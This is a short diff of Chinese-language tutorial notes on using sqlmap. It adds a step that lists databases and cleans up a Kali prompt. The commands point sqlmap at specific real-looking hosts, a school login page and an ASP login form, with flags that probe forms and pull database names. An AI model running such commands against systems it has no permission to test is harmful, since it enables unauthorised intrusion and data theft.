@@ -34,7 +34,7 @@ python sqlmap.py -u "https://ies5-rc.teammodel.net/login/student"  --batch --ban
 * 1、判断是否有post注入？
 ```
 
-root@Kali：~# sqlmap -u http://vip.fj0730.cn/login.asp --forms
+sqlmap -u http://vip.fj0730.cn/login.asp --forms
 ```
 順利的話，可以得到哪種資料庫
 
@@ -46,6 +46,13 @@ root@Kali：~# sqlmap -u http://vip.fj0730.cn/login.asp --forms
 输入python sqlmap.py -u “[http://219.153.49.228:46548/new_list.php?id=1”](http://219.153.49.228:46548/new_list.php?id=1%E2%80%9D) --current-db
 这里引号内是需要注入的网址，“–current-db”则是获取数据库名
 ```
+
+### 2、查找数据库
+
+```
+sqlmap -u http://vip.fj0730.cn/login.asp --forms --dbs
+```
+
 
 * 由 chrome 中的 payload ，找出 post 的參數
 
